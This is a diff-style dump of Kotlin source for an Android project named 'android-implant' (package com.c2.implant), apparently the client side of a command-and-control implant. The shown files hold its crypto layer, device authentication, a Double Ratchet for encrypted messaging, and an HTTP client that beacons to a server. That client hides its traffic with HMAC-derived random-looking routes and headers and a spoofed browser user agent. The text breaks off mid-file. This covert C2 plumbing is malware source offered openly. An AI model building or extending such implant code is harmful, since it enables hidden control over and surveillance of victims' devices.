+        val out = ByteArray(len)
+        gen.generateBytes(out, 0, len)
+        return out
+    }
+
+    fun hmac(key: ByteArray, data: ByteArray): ByteArray {
+        val mac = HMac(SHA256Digest())
+        mac.init(KeyParameter(key))
+        mac.update(data, 0, data.size)
+        val out = ByteArray(mac.macSize)
+        mac.doFinal(out, 0)
+        return out
+    }
+
+    /**
+     * Generates a random nonce and returns nonce || ct || tag.
+     * Use aesGcmDecrypt(key, blob, aad) to reverse.
+     */
+    fun aesGcmEncrypt(key: ByteArray, plaintext: ByteArray,
+                      aad: ByteArray): ByteArray {
+        val nonce = ByteArray(NONCE_LEN).also { rng.nextBytes(it) }
+        val ct = aesGcmEncryptWithNonce(key, plaintext, nonce, aad)
+        return nonce + ct
+    }
+
+    /**
+     * Encrypts with an explicit nonce. Returns ct || tag (no nonce prefix).
+     */
+    fun aesGcmEncryptWithNonce(key: ByteArray, plaintext: ByteArray,
+                               nonce: ByteArray, aad: ByteArray): ByteArray {
+        val cipher = Cipher.getInstance("AES/GCM/NoPadding")
+        cipher.init(Cipher.ENCRYPT_MODE,
+            SecretKeySpec(key, "AES"),
+            GCMParameterSpec(TAG_BITS, nonce))
+        cipher.updateAAD(aad)
+        return cipher.doFinal(plaintext)
+    }
+
+    /**
+     * Decrypts nonce || ct || tag (as produced by aesGcmEncrypt).
+     * Returns null on failure.
+     */
+    fun aesGcmDecrypt(key: ByteArray, blob: ByteArray,
+                      aad: ByteArray): ByteArray? {
+        return try {
+            val nonce = blob.copyOfRange(0, NONCE_LEN)
+            val ct = blob.copyOfRange(NONCE_LEN, blob.size)
+            aesGcmDecryptWithNonce(key, ct, nonce, aad)
+        } catch (_: Exception) { null }
+    }
+
+    /**
+     * Decrypts ct || tag with an explicit nonce.
+     * Returns null on failure.
+     */
+       fun aesGcmDecryptWithNonce(key: ByteArray, ct: ByteArray,
+                               nonce: ByteArray, aad: ByteArray): ByteArray? {
+        return try {
+            val cipher = Cipher.getInstance("AES/GCM/NoPadding")
+            cipher.init(Cipher.DECRYPT_MODE,
+                SecretKeySpec(key, "AES"),
+                GCMParameterSpec(TAG_BITS, nonce))
+            cipher.updateAAD(aad)
+            cipher.doFinal(ct)
+        } catch (t: Throwable) {
+            android.util.Log.w("dr-init",
+                "gcm fail: ${t.javaClass.simpleName}: ${t.message} " +
+                "keyLen=${key.size} ctLen=${ct.size} nonceLen=${nonce.size} aadLen=${aad.size}")
+            null
+        }
+    }
+
+    fun b64(bytes: ByteArray): String =
+        Base64.encodeToString(bytes, Base64.NO_WRAP)
+    fun b64d(s: String): ByteArray =
+        Base64.decode(s, Base64.NO_WRAP)
+    fun b64url(bytes: ByteArray): String =
+        Base64.encodeToString(bytes,
+            Base64.URL_SAFE or Base64.NO_WRAP or Base64.NO_PADDING)
+    fun b64urld(s: String): ByteArray =
+        Base64.decode(s,
+            Base64.URL_SAFE or Base64.NO_WRAP or Base64.NO_PADDING)
+    fun hex(bytes: ByteArray): String =
+        bytes.joinToString("") { "%02x".format(it) }
+
+    fun ctEq(a: ByteArray, b: ByteArray): Boolean {
+        if (a.size != b.size) return false
+        var r = 0
+        for (i in a.indices) r = r or (a[i].toInt() xor b[i].toInt())
+        return r == 0
+    }
+}
+=== FILE: android-implant\app\src\main\java\com\c2\implant\core\DeviceAuth.kt ===
+package com.c2.implant.core
+
+object DeviceAuth {
+    fun authKey(psk: String, deviceId: String): ByteArray =
+        CryptoLayer.hkdf(
+            psk.toByteArray(),
+            deviceId.toByteArray(),
+            "c2-device-auth-v4".toByteArray()
+        )
+
+    fun sealedSenderId(psk: String, deviceId: String, counter: Long): String {
+    val key = CryptoLayer.hkdf(
+        psk.toByteArray(),
+        deviceId.toByteArray(),
+        "c2-sealed-sender-v4".toByteArray()
+    )
+    val mac = CryptoLayer.hmac(key, counter.toString().toByteArray())
+    return android.util.Base64.encodeToString(
+        mac.copyOfRange(0, 16),
+        android.util.Base64.URL_SAFE or android.util.Base64.NO_WRAP
+    )
+}
+
+    fun sign(psk: String, deviceId: String, method: String, path: String,
+             timestamp: String, counter: String, body: ByteArray): String {
+        val bodyHash = CryptoLayer.hex(
+            java.security.MessageDigest.getInstance("SHA-256").digest(body))
+        val canonical = "$method\n$path\n$timestamp\n$counter\n$bodyHash"
+        val mac = CryptoLayer.hmac(authKey(psk, deviceId),
+            canonical.toByteArray())
+        return CryptoLayer.hex(mac)
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\core\DoubleRatchet.kt ===
+package com.c2.implant.core
+
+import org.bouncycastle.crypto.agreement.X25519Agreement
+import org.bouncycastle.crypto.generators.X25519KeyPairGenerator
+import org.bouncycastle.crypto.params.X25519KeyGenerationParameters
+import org.bouncycastle.crypto.params.X25519PrivateKeyParameters
+import org.bouncycastle.crypto.params.X25519PublicKeyParameters
+import java.io.ByteArrayOutputStream
+import java.security.SecureRandom
+import java.util.concurrent.ConcurrentHashMap
+
+class DoubleRatchet private constructor(
+    var rootKey: ByteArray,
+    var sendChain: ByteArray,
+    var recvChain: ByteArray,
+    var dhSelfPriv: X25519PrivateKeyParameters,
+    var dhSelfPub: X25519PublicKeyParameters,
+    var dhRemotePub: X25519PublicKeyParameters?,
+    var sendHk: ByteArray,
+    var recvHk: ByteArray,
+    var nextSendHk: ByteArray,
+    var nextRecvHk: ByteArray,
+) {
+    var sendSeq = 0
+    var recvSeq = 0
+    var prevSendSeq = 0
+
+    val skipped = ConcurrentHashMap<String, Array<ByteArray>>()
+
+    companion object {
+        private val rng = SecureRandom()
+        const val MAX_SKIP = 64
+
+        private val KDF_RK = "c2-dr-root-v2".toByteArray()
+        private val KDF_MK = "c2-dr-msg-v2".toByteArray()
+        private val KDF_HK = "c2-dr-hdr-key-v2".toByteArray()
+        private val KDF_NH = "c2-dr-next-hdr-v2".toByteArray()
+
+        private val EMPTY_CHAIN = ByteArray(32)
+        private val EMPTY_HK = ByteArray(32)
+
+        private const val WIRE_VERSION = 3
+        private const val ALGORITHM = 3
+        private const val RATCHET_VERSION = 1
+        private const val HEADER_NONCE_LEN = 12
+        private const val MESSAGE_NONCE_LEN = 12
+        private const val HEADER_PLAINTEXT_LEN = 40
+        private const val DH_PUB_LEN = 32
+
+        fun init(sharedSecret: ByteArray,
+                 localPriv: ByteArray,
+                 localPub: ByteArray,
+                 remotePub: ByteArray,
+                 weAreInitiator: Boolean): DoubleRatchet {
+            val selfPriv = X25519PrivateKeyParameters(localPriv, 0)
+            val selfPub = X25519PublicKeyParameters(localPub, 0)
+            val remote = X25519PublicKeyParameters(remotePub, 0)
+
+            val rootInit = CryptoLayer.hkdf(
+                sharedSecret, ByteArray(32), KDF_RK, 64)
+            val rootKey = rootInit.copyOfRange(0, 32)
+
+            val agr = X25519Agreement()
+            agr.init(selfPriv)
+            val dhOut = ByteArray(agr.agreementSize)
+            agr.calculateAgreement(remote, dhOut, 0)
+
+            val rkOut = kdfRk(rootKey, dhOut)
+            val newRoot = rkOut[0]
+            val chainKey = rkOut[1]
+            val nextHk = rkOut[2]
+
+            val hkA = kdfHk(newRoot, KDF_HK)
+            val hkB = kdfHk(newRoot, KDF_NH)
+
+            // Header-key schedule, matched to what the server actually uses.
+            //
+            // Python initialise_ratchet responder assigns:
+            //   send_hk=EMPTY_HK  recv_hk=hk_a
+            //   next_send_hk=hk_b next_recv_hk=nh
+            //
+            // Python _dh_ratchet_send fires on the responder's first encrypt
+            // (send_chain is EMPTY_CHAIN), and does send_hk = next_send_hk.
+            // So the first ciphertext's header is encrypted with hk_b.
+            //
+            // The client can open that header only from its candidate list,
+            // which is {recvHk, nextRecvHk}. recvHk is hkA on the responder.
+            // Therefore nextRecvHk must be hkB on the responder.
+            //
+            // Kotlin hkA == Python hk_a, Kotlin hkB == Python hk_b,
+            // Kotlin nextHk == Python nh.
+            return DoubleRatchet(
+                rootKey = newRoot,
+                sendChain = if (weAreInitiator) chainKey else EMPTY_CHAIN,
+                recvChain = if (weAreInitiator) EMPTY_CHAIN else chainKey,
+                dhSelfPriv = selfPriv,
+                dhSelfPub = selfPub,
+                dhRemotePub = remote,
+                sendHk = if (weAreInitiator) hkA else EMPTY_HK,
+                recvHk = if (weAreInitiator) EMPTY_HK else hkA,
+                nextSendHk = nextHk,
+                nextRecvHk = hkB,
+            ).also {
+                android.util.Log.i("dr-init",
+                    "initiator=$weAreInitiator " +
+                    "hkA=${CryptoLayer.hex(hkA)} " +
+                    "hkB=${CryptoLayer.hex(hkB)} " +
+                    "nextHk=${CryptoLayer.hex(nextHk)} " +
+                    "sendHk=${CryptoLayer.hex(it.sendHk)} " +
+                    "recvHk=${CryptoLayer.hex(it.recvHk)} " +
+                    "nextSendHk=${CryptoLayer.hex(it.nextSendHk)} " +
+                    "nextRecvHk=${CryptoLayer.hex(it.nextRecvHk)}")
+            }
+        }
+
+        fun fromParts(rootKey: ByteArray,
+                      sendChain: ByteArray,
+                      recvChain: ByteArray,
+                      dhSelfPriv: ByteArray,
+                      dhSelfPub: ByteArray,
+                      dhRemotePub: ByteArray?,
+                      sendHk: ByteArray,
+                      recvHk: ByteArray,
+                      nextSendHk: ByteArray,
+                      nextRecvHk: ByteArray,
+                      sendSeq: Int, recvSeq: Int, prevSendSeq: Int,
+                      skipped: Map<String, Array<ByteArray>>): DoubleRatchet {
+            val r = DoubleRatchet(
+                rootKey = rootKey,
+                sendChain = sendChain,
+                recvChain = recvChain,
+                dhSelfPriv = X25519PrivateKeyParameters(dhSelfPriv, 0),
+                dhSelfPub = X25519PublicKeyParameters(dhSelfPub, 0),
+                dhRemotePub = dhRemotePub?.let { X25519PublicKeyParameters(it, 0) },
+                sendHk = sendHk, recvHk = recvHk,
+                nextSendHk = nextSendHk, nextRecvHk = nextRecvHk,
+            )
+            r.sendSeq = sendSeq
+            r.recvSeq = recvSeq
+            r.prevSendSeq = prevSendSeq
+            r.skipped.putAll(skipped)
+            return r
+        }
+
+        fun fromString(s: String): DoubleRatchet {
+            val o = J.parse(s)
+            val rk = CryptoLayer.b64d(J.str(o, "rk")!!)
+            val sc = CryptoLayer.b64d(J.str(o, "sc")!!)
+            val rc = CryptoLayer.b64d(J.str(o, "rc")!!)
+            val dsp = CryptoLayer.b64d(J.str(o, "dsp")!!)
+            val dspub = CryptoLayer.b64d(J.str(o, "dspub")!!)
+            val drp = J.str(o, "drp")?.let { CryptoLayer.b64d(it) }
+            val shk = CryptoLayer.b64d(J.str(o, "shk")!!)
+            val rhk = CryptoLayer.b64d(J.str(o, "rhk")!!)
+            val nshk = CryptoLayer.b64d(J.str(o, "nshk")!!)
+            val nrhk = CryptoLayer.b64d(J.str(o, "nrhk")!!)
+            val ss = J.int(o, "ss") ?: 0
+            val rs = J.int(o, "rs") ?: 0
+            val pss = J.int(o, "pss") ?: 0
+
+            val skippedMap = HashMap<String, Array<ByteArray>>()
+            val arr = o["skipped"]
+            if (arr is kotlinx.serialization.json.JsonArray) {
+                for (el in arr) {
+                    val eo = el as? kotlinx.serialization.json.JsonObject ?: continue
+                    val k = J.str(eo, "k") ?: continue
+                    val mk = CryptoLayer.b64d(J.str(eo, "mk")!!)
+                    val hk = CryptoLayer.b64d(J.str(eo, "hk")!!)
+                    skippedMap[k] = arrayOf(mk, hk)
+                }
+            }
+
+            return fromParts(rk, sc, rc, dsp, dspub, drp,
+                             shk, rhk, nshk, nrhk, ss, rs, pss, skippedMap)
+        }
+
+        private fun kdfRk(rk: ByteArray, dhOut: ByteArray): Array<ByteArray> {
+            val out = CryptoLayer.hkdf(dhOut, rk, KDF_RK, 96)
+            return arrayOf(
+                out.copyOfRange(0, 32),
+                out.copyOfRange(32, 64),
+                out.copyOfRange(64, 96),
+            )
+        }
+
+        private fun kdfHk(rk: ByteArray, info: ByteArray): ByteArray =
+            CryptoLayer.hkdf(rk, ByteArray(32), info, 32)
+
+        private fun kdfCk(ck: ByteArray): Pair<ByteArray, ByteArray> {
+            val mk = CryptoLayer.hmac(ck, byteArrayOf(1))
+            val newCk = CryptoLayer.hmac(ck, byteArrayOf(2))
+            return Pair(newCk, mk)
+        }
+
+        private fun kdfMk(mkSeed: ByteArray): ByteArray =
+            CryptoLayer.hkdf(mkSeed, ByteArray(32), KDF_MK, 32)
+    }
+
+    private fun dhRatchetSend() {
+        prevSendSeq = sendSeq
+        sendSeq = 0
+
+        val gen = X25519KeyPairGenerator()
+        gen.init(X25519KeyGenerationParameters(rng))
+        val kp = gen.generateKeyPair()
+        val newPriv = kp.private as X25519PrivateKeyParameters
+        val newPub = kp.public as X25519PublicKeyParameters
+
+        val remote = dhRemotePub
+            ?: throw IllegalStateException("cannot send ratchet without remote pub")
+
+        val agr = X25519Agreement()
+        agr.init(newPriv)
+        val dhOut = ByteArray(agr.agreementSize)
+        agr.calculateAgreement(remote, dhOut, 0)
+
+        val rkOut = kdfRk(rootKey, dhOut)
+        rootKey = rkOut[0]
+        sendChain = rkOut[1]
+
+        dhSelfPriv = newPriv
+        dhSelfPub = newPub
+
+        sendHk = nextSendHk
+        nextSendHk = rkOut[2]
+
+        android.util.Log.i("dr-init",
+            "dhRatchetSend sendHk=${CryptoLayer.hex(sendHk)} " +
+            "nextSendHk=${CryptoLayer.hex(nextSendHk)}")
+    }
+
+    private fun dhRatchetRecv(remotePub: ByteArray, pn: Int) {
+        val remote = X25519PublicKeyParameters(remotePub, 0)
+
+        if (!recvChain.contentEquals(EMPTY_CHAIN) && dhRemotePub != null) {
+            if (pn - recvSeq > MAX_SKIP) throw IllegalStateException("MAX_SKIP")
+            val oldPubHex = CryptoLayer.hex(dhRemotePub!!.encoded)
+            while (recvSeq < pn) {
+                val (nck, mkSeed) = kdfCk(recvChain)
+                recvChain = nck
+                val mk = kdfMk(mkSeed)
+                skipped["$oldPubHex:$recvSeq"] = arrayOf(mk, recvHk.copyOf())
+                recvSeq++
+            }
+        }
+
+        val agr = X25519Agreement()
+        agr.init(dhSelfPriv)
+        val dhOut = ByteArray(agr.agreementSize)
+        agr.calculateAgreement(remote, dhOut, 0)
+        android.util.Log.w("dr-init",
+            "dhRatchetRecv dhSelfPub=${CryptoLayer.hex(dhSelfPub.encoded)} " +
+            "remotePub=${CryptoLayer.hex(remotePub)} " +
+            "dhOut=${CryptoLayer.hex(dhOut)}")
+        val rkOut = kdfRk(rootKey, dhOut)
+        rootKey = rkOut[0]
+        recvChain = rkOut[1]
+        recvSeq = 0
+        dhRemotePub = remote
+
+        recvHk = nextRecvHk
+        nextRecvHk = rkOut[2]
+        sendChain = EMPTY_CHAIN
+
+        android.util.Log.i("dr-init",
+            "dhRatchetRecv recvHk=${CryptoLayer.hex(recvHk)} " +
+            "nextRecvHk=${CryptoLayer.hex(nextRecvHk)}")
+    }
+
+    private fun skipRecvChain(untilSeq: Int) {
+        val remote = dhRemotePub ?: return
+        if (untilSeq - recvSeq > MAX_SKIP) throw IllegalStateException("MAX_SKIP")
+        val pubHex = CryptoLayer.hex(remote.encoded)
+        while (recvSeq < untilSeq) {
+            val (nck, mkSeed) = kdfCk(recvChain)
+            recvChain = nck
+            val mk = kdfMk(mkSeed)
+            skipped["$pubHex:$recvSeq"] = arrayOf(mk, recvHk.copyOf())
+            recvSeq++
+        }
+    }
+
+    fun encrypt(plaintext: ByteArray, aad: ByteArray = ByteArray(0)): String {
+        if (sendChain.contentEquals(EMPTY_CHAIN) || dhRemotePub == null) {
+            dhRatchetSend()
+        }
+        val (nck, mkSeed) = kdfCk(sendChain)
+        sendChain = nck
+        val mk = kdfMk(mkSeed)
+
+        val seq = sendSeq
+        sendSeq++
+
+        val headerPlain = ByteArray(HEADER_PLAINTEXT_LEN)
+        writeU32(headerPlain, 0, seq)
+        System.arraycopy(dhSelfPub.encoded, 0, headerPlain, 4, DH_PUB_LEN)
+        writeU32(headerPlain, 36, prevSendSeq)
+
+        val headerNonce = ByteArray(HEADER_NONCE_LEN).also { rng.nextBytes(it) }
+        val headerCt = CryptoLayer.aesGcmEncryptWithNonce(
+            sendHk, headerPlain, headerNonce, ByteArray(0))
+
+        val messageNonce = ByteArray(MESSAGE_NONCE_LEN).also { rng.nextBytes(it) }
+        val msgCt = CryptoLayer.aesGcmEncryptWithNonce(
+            mk, plaintext, messageNonce, headerCt + aad)
+                android.util.Log.e("dr-send",
+            "seq=$seq mk=${CryptoLayer.hex(mk)} sendHk=${CryptoLayer.hex(sendHk)} aad=${CryptoLayer.hex(aad)} mnonce=${CryptoLayer.hex(messageNonce)} msgCtLen=${msgCt.size}")
+
+        val out = ByteArrayOutputStream()
+        out.write(WIRE_VERSION)
+        out.write(ALGORITHM)
+        out.write(RATCHET_VERSION)
+        out.write(u32(seq))
+        out.write(dhSelfPub.encoded)
+        out.write(headerNonce.size)
+        out.write(headerNonce)
+        out.write(u16(headerCt.size))
+        out.write(headerCt)
+        out.write(messageNonce)
+        out.write(msgCt)
+        return CryptoLayer.b64(out.toByteArray())
+    }
+
+    fun decrypt(tokenB64: String, aad: ByteArray = ByteArray(0)): ByteArray? {
+        return try {
+            val raw = CryptoLayer.b64d(tokenB64)
+            if (raw.size < 3 + 4 + DH_PUB_LEN + 1 + HEADER_NONCE_LEN + 2 + 16 + MESSAGE_NONCE_LEN) return null
+            if (raw[0].toInt() != WIRE_VERSION) return null
+            if (raw[1].toInt() != ALGORITHM) return null
+            if (raw[2].toInt() != RATCHET_VERSION) return null
+
+            val seq = readU32(raw, 3)
+            val senderPub = raw.copyOfRange(7, 7 + DH_PUB_LEN)
+            var off = 7 + DH_PUB_LEN
+
+            val hdrNonceLen = raw[off].toInt() and 0xff
+            off += 1
+            if (hdrNonceLen != HEADER_NONCE_LEN) return null
+            val hdrNonce = raw.copyOfRange(off, off + hdrNonceLen)
+            off += hdrNonceLen
+
+            val hdrCtLen = readU16(raw, off)
+            off += 2
+            if (off + hdrCtLen > raw.size) return null
+            val hdrCt = raw.copyOfRange(off, off + hdrCtLen)
+            off += hdrCtLen
+
+            if (off + MESSAGE_NONCE_LEN > raw.size) return null
+            val msgNonce = raw.copyOfRange(off, off + MESSAGE_NONCE_LEN)
+            off += MESSAGE_NONCE_LEN
+            val msgCt = raw.copyOfRange(off, raw.size)
+
+            android.util.Log.i("dr-cand",
+                "wire seq=$seq senderPub=${CryptoLayer.hex(senderPub)} " +
+                "recvHk=${CryptoLayer.hex(recvHk)} " +
+                "nextRecvHk=${CryptoLayer.hex(nextRecvHk)} " +
+                "nextSendHk=${CryptoLayer.hex(nextSendHk)}")
+
+            var headerPlain: ByteArray? = null
+            var usedHkIdx = -1
+            var usedKind: String? = null
+
+            val candidates = ArrayList<Pair<ByteArray, String>>()
+            if (!recvHk.contentEquals(EMPTY_HK)) candidates.add(recvHk to "cur")
+            if (!nextRecvHk.contentEquals(EMPTY_HK) &&
+                !nextRecvHk.contentEquals(recvHk)) candidates.add(nextRecvHk to "next")
+            for (entry in skipped.values) {
+                val hk = entry[1]
+                if (hk.contentEquals(EMPTY_HK)) continue
+                var dup = false
+                for (c in candidates) if (c.first.contentEquals(hk)) { dup = true; break }
+                if (!dup) candidates.add(hk to "old")
+            }
+
+            for ((idx, pair) in candidates.withIndex()) {
+                val hk = pair.first
+                val tag = pair.second
+                val pt = CryptoLayer.aesGcmDecryptWithNonce(
+                    hk, hdrCt, hdrNonce, ByteArray(0))
+                if (pt != null && pt.size == HEADER_PLAINTEXT_LEN) {
+                    headerPlain = pt
+                    usedHkIdx = idx
+                    usedKind = tag
+                    break
+                }
+            }
+
+            if (headerPlain == null) return null
+
+            val hp = headerPlain
+            val hdrSeq = readU32(hp, 0)
+            val hdrPub = hp.copyOfRange(4, 36)
+            val pn = readU32(hp, 36)
+            if (hdrSeq != seq) return null
+            if (!hdrPub.contentEquals(senderPub)) return null
+
+            val pubHex = CryptoLayer.hex(senderPub)
+
+            val cached = skipped["$pubHex:$seq"]
+            if (cached != null) {
+                if (!cached[1].contentEquals(candidates[usedHkIdx].first)) return null
+                skipped.remove("$pubHex:$seq")
+                return CryptoLayer.aesGcmDecryptWithNonce(
+                    cached[0], msgCt, msgNonce, hdrCt + aad)
+            }
+
+            if (usedKind == "old") return null
+
+            if (usedKind == "cur") {
+                val rp = dhRemotePub
+                if (rp == null || !rp.encoded.contentEquals(senderPub)) return null
+            } else {
+                val rp = dhRemotePub
+                if (rp != null && rp.encoded.contentEquals(senderPub)) return null
+                dhRatchetRecv(senderPub, pn)
+            }
+
+            if (seq < recvSeq) return null
+            if (seq - recvSeq > MAX_SKIP) return null
+            skipRecvChain(seq)
+
+           val (nck, mkSeed) = kdfCk(recvChain)
+            recvChain = nck
+            recvSeq += 1
+            val mk = kdfMk(mkSeed)
+            android.util.Log.w("dr-init",
+                "decrypt final: seq=$seq mk=${CryptoLayer.hex(mk)} " +
+                "mkSeed=${CryptoLayer.hex(mkSeed)} " +
+                "recvChainAfter=${CryptoLayer.hex(recvChain)} " +
+                "hdrCtLen=${hdrCt.size} aadLen=${aad.size} msgCtLen=${msgCt.size}")
+
+            CryptoLayer.aesGcmDecryptWithNonce(mk, msgCt, msgNonce, hdrCt + aad)
+        } catch (_: Throwable) {
+            null
+        }
+    }
+
+    fun serialize(): String {
+        val o = J.obj()
+            .put("rk", CryptoLayer.b64(rootKey))
+            .put("sc", CryptoLayer.b64(sendChain))
+            .put("rc", CryptoLayer.b64(recvChain))
+            .put("dsp", CryptoLayer.b64(dhSelfPriv.encoded))
+            .put("dspub", CryptoLayer.b64(dhSelfPub.encoded))
+            .put("ss", sendSeq)
+            .put("rs", recvSeq)
+            .put("pss", prevSendSeq)
+            .put("shk", CryptoLayer.b64(sendHk))
+            .put("rhk", CryptoLayer.b64(recvHk))
+            .put("nshk", CryptoLayer.b64(nextSendHk))
+            .put("nrhk", CryptoLayer.b64(nextRecvHk))
+        dhRemotePub?.let { o.put("drp", CryptoLayer.b64(it.encoded)) }
+
+        val skippedArr = skipped.entries.map { (k, v) ->
+            J.obj()
+                .put("k", k)
+                .put("mk", CryptoLayer.b64(v[0]))
+                .put("hk", CryptoLayer.b64(v[1]))
+                .build()
+        }
+        o.putArray("skipped", skippedArr)
+        return o.build().toString()
+    }
+
+    private fun readU32(b: ByteArray, off: Int): Int =
+        ((b[off].toInt() and 0xff) shl 24) or
+        ((b[off + 1].toInt() and 0xff) shl 16) or
+        ((b[off + 2].toInt() and 0xff) shl 8) or
+        (b[off + 3].toInt() and 0xff)
+
+    private fun readU16(b: ByteArray, off: Int): Int =
+        ((b[off].toInt() and 0xff) shl 8) or (b[off + 1].toInt() and 0xff)
+
+    private fun writeU32(b: ByteArray, off: Int, v: Int) {
+        b[off] = ((v ushr 24) and 0xff).toByte()
+        b[off + 1] = ((v ushr 16) and 0xff).toByte()
+        b[off + 2] = ((v ushr 8) and 0xff).toByte()
+        b[off + 3] = (v and 0xff).toByte()
+    }
+
+    private fun u32(v: Int): ByteArray = ByteArray(4).also { writeU32(it, 0, v) }
+
+    private fun u16(v: Int): ByteArray = byteArrayOf(
+        ((v ushr 8) and 0xff).toByte(),
+        (v and 0xff).toByte()
+    )
+}
+=== FILE: android-implant\app\src\main\java\com\c2\implant\core\HttpClient.kt ===
+package com.c2.implant.core
+
+import okhttp3.*
+import okhttp3.MediaType.Companion.toMediaType
+import okhttp3.RequestBody.Companion.toRequestBody
+import java.util.concurrent.TimeUnit
+import java.util.concurrent.atomic.AtomicLong
+
+class HttpClient(
+    private val cfg: ImplantConfig,
+    private val routes: RouteDeriver,
+    val counter: AtomicLong = AtomicLong(System.currentTimeMillis())
+) {
+    private val client: OkHttpClient
+
+    init {
+        client = OkHttpClient.Builder()
+            .connectTimeout(20, TimeUnit.SECONDS)
+            .readTimeout(30, TimeUnit.SECONDS)
+            .writeTimeout(30, TimeUnit.SECONDS)
+            .retryOnConnectionFailure(true)
+            .followRedirects(false)
+            .build()
+    }
+
+    private fun buildHeaders(method: String, path: String,
+                             body: ByteArray): Headers {
+        val c = counter.incrementAndGet()
+        val ts = (System.currentTimeMillis() / 1000).toString()
+        val ctr = c.toString()
+        val sig = DeviceAuth.sign(cfg.psk, cfg.deviceId, method, path,
+            ts, ctr, body)
+        val sealed = DeviceAuth.sealedSenderId(cfg.psk, cfg.deviceId, c)
+        return Headers.Builder()
+            .add(routes.header("device_id"), cfg.deviceId)
+            .add(routes.header("psk"), cfg.psk)
+            .add(routes.header("timestamp"), ts)
+            .add(routes.header("counter"), ctr)
+            .add(routes.header("signature"), sig)
+            .add(routes.header("sealed_id"), sealed)
+            .add(routes.header("protocol"), "4")
+            .add("Content-Type", "application/json")
+            .add("User-Agent", "Mozilla/5.0")
+            .build()
+    }
+
+    fun post(pathLogical: String, body: ByteArray): Response {
+        val path = routes.route(pathLogical)
+        val headers = buildHeaders("POST", path, body)
+        val req = Request.Builder()
+            .url(cfg.serverUrl + path)
+            .headers(headers)
+            .post(body.toRequestBody("application/json".toMediaType()))
+            .build()
+        return client.newCall(req).execute()
+    }
+
+    fun get(pathLogical: String): Response {
+        val path = routes.route(pathLogical)
+        val headers = buildHeaders("GET", path, ByteArray(0))
+        val req = Request.Builder()
+            .url(cfg.serverUrl + path)
+            .headers(headers)
+            .get()
+            .build()
+        return client.newCall(req).execute()
+    }
+}
+=== FILE: android-implant\app\src\main\java\com\c2\implant\core\Json.kt ===
+package com.c2.implant.core
+
+import kotlinx.serialization.json.Json
+import kotlinx.serialization.json.JsonArray
+import kotlinx.serialization.json.JsonElement
+import kotlinx.serialization.json.JsonObject
+import kotlinx.serialization.json.JsonPrimitive
+import kotlinx.serialization.json.booleanOrNull
+import kotlinx.serialization.json.contentOrNull
+import kotlinx.serialization.json.doubleOrNull
+import kotlinx.serialization.json.intOrNull
+import kotlinx.serialization.json.jsonArray
+import kotlinx.serialization.json.jsonObject
+import kotlinx.serialization.json.jsonPrimitive
+import kotlinx.serialization.json.longOrNull
+
+object J {
+    val json = Json {
+        ignoreUnknownKeys = true
+        isLenient = true
+    }
+
+    fun obj(): JsonObjectBuilder = JsonObjectBuilder()
+
+    fun parse(s: String): JsonObject =
+        json.parseToJsonElement(s).jsonObject
+
+    fun str(o: JsonObject, key: String): String? =
+        try { o[key]?.jsonPrimitive?.contentOrNull } catch (_: Throwable) { null }
+
+    fun long(o: JsonObject, key: String): Long? =
+        try { o[key]?.jsonPrimitive?.longOrNull } catch (_: Throwable) { null }
+
+    fun int(o: JsonObject, key: String): Int? =
+        try { o[key]?.jsonPrimitive?.intOrNull } catch (_: Throwable) { null }
+
+    fun double(o: JsonObject, key: String): Double? =
+        try { o[key]?.jsonPrimitive?.doubleOrNull } catch (_: Throwable) { null }
+
+    fun bool(o: JsonObject, key: String): Boolean? =
+        try { o[key]?.jsonPrimitive?.booleanOrNull } catch (_: Throwable) { null }
+
+    fun arr(o: JsonObject, key: String): List<JsonObject>? =
+        try {
+            o[key]?.jsonArray?.mapNotNull { it as? JsonObject }
+        } catch (_: Throwable) { null }
+
+    class JsonObjectBuilder {
+        private val backing = LinkedHashMap<String, JsonElement>()
+
+        fun put(k: String, v: String): JsonObjectBuilder {
+            backing[k] = JsonPrimitive(v)
+            return this
+        }
+
+        fun put(k: String, v: Int): JsonObjectBuilder {
+            backing[k] = JsonPrimitive(v)
+            return this
+        }
+
+        fun put(k: String, v: Long): JsonObjectBuilder {
+            backing[k] = JsonPrimitive(v)
+            return this
+        }
+
+        fun put(k: String, v: Double): JsonObjectBuilder {
+            backing[k] = JsonPrimitive(v)
+            return this
+        }
+
+        fun put(k: String, v: Float): JsonObjectBuilder {
+            backing[k] = JsonPrimitive(v)
+            return this
+        }
+
+        fun put(k: String, v: Boolean): JsonObjectBuilder {
+            backing[k] = JsonPrimitive(v)
+            return this
+        }
+
+        fun put(k: String, v: JsonElement): JsonObjectBuilder {
+            backing[k] = v
+            return this
+        }
+
+        fun put(k: String, v: JsonObject): JsonObjectBuilder {
+            backing[k] = v
+            return this
+        }
+
+        fun putArray(k: String, v: List<JsonElement>): JsonObjectBuilder {
+            backing[k] = JsonArray(v)
+            return this
+        }
+
+        fun build(): JsonObject = JsonObject(backing)
+    }
+}
+=== FILE: android-implant\app\src\main\java\com\c2\implant\core\Routes.kt ===
+package com.c2.implant.core
+
+class RouteDeriver(routeSeedB64: String) {
+    private val seed = CryptoLayer.b64d(routeSeedB64)
+
+    fun route(logical: String): String {
+        val h = CryptoLayer.hex(CryptoLayer.hmac(seed,
+            logical.toByteArray()))
+        return "/" + h.substring(0, 24)
+    }
+
+    fun header(logical: String): String {
+        val h = CryptoLayer.hex(CryptoLayer.hmac(seed,
+            ("hdr:" + logical).toByteArray()))
+        return "X-" + h.substring(0, 16).uppercase()
+    }
+}
+
+=== FILE: android-implant\app\src\main\java\com\c2\implant\core\SecureStore.kt ===
+package com.c2.implant.core
+
+import android.content.Context
+import android.security.keystore.KeyGenParameterSpec
+import android.security.keystore.KeyProperties
+import java.security.KeyStore
+import javax.crypto.Cipher
+import javax.crypto.KeyGenerator
+import javax.crypto.SecretKey
+import javax.crypto.spec.GCMParameterSpec
+
+object SecureStore {
+    private const val ANDROID_KEYSTORE = "AndroidKeyStore"
+    private const val KEY_ALIAS = "implant_store_key_v1"
+    private const val GCM_TAG_BITS = 128
+    private const val IV_LEN = 12
+
+    private fun getOrCreateKey(): SecretKey {
+        val ks = KeyStore.getInstance(ANDROID_KEYSTORE).apply { load(null) }
+        ks.getKey(KEY_ALIAS, null)?.let { return it as SecretKey }
+
+        val kg = KeyGenerator.getInstance(
+            KeyProperties.KEY_ALGORITHM_AES, ANDROID_KEYSTORE)
+        val spec = KeyGenParameterSpec.Builder(
+            KEY_ALIAS,
+            KeyProperties.PURPOSE_ENCRYPT or KeyProperties.PURPOSE_DECRYPT
+        )
+            .setBlockModes(KeyProperties.BLOCK_MODE_GCM)
